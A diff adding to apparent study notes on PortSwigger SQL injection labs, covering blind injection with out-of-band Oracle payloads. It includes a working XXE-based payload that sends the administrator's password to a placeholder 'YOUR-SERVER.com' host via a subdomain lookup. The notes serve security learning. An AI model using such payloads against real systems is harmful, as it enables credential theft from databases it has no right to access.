@@ -279,3 +279,16 @@ SQL Injection is a vulnerability where an attacker can interfere with the querie
 *   OAST is used when a vulnerability is entirely blind and time-delays are not possible.
 *   Payload used: `TrackingId=xyz'||(SELECT EXTRACTVALUE(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://YOUR-SERVER"> %remote;]>'),'/l'))||'`
 *   The `EXTRACTVALUE` and `xmltype` functions force the Oracle database to make an external HTTP request to the specified server.
+
+
+## 🧪 Lab 17: Blind SQL injection with out-of-band data exfiltration (Practitioner Level) - [Skipped]
+**Concept:** Using OAST (Out-of-Band Application Security Testing) to exfiltrate sensitive data (like passwords) to an external server via DNS/HTTP requests, by embedding the data in the subdomain of the request.
+
+**Why Skipped?**
+*   Like the previous lab, PortSwigger's firewall prevents the lab server from communicating with arbitrary third-party servers.
+*   Requires Burp Collaborator (Pro version) to receive and inspect the exfiltrated data in the DNS/HTTP request.
+
+**Learning Points (How it works in theory):**
+*   Instead of just triggering an interaction, we use string concatenation to send the stolen data to the external server.
+*   Example Payload: `TrackingId=xyz'||(SELECT EXTRACTVALUE(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://'||(SELECT password FROM users WHERE username='administrator')||'.YOUR-SERVER.com"> %remote;]>'),'/l'))||'`
+*   The external server's logs would show a request to `password.YOUR-SERVER.com`, revealing the password in the subdomain.
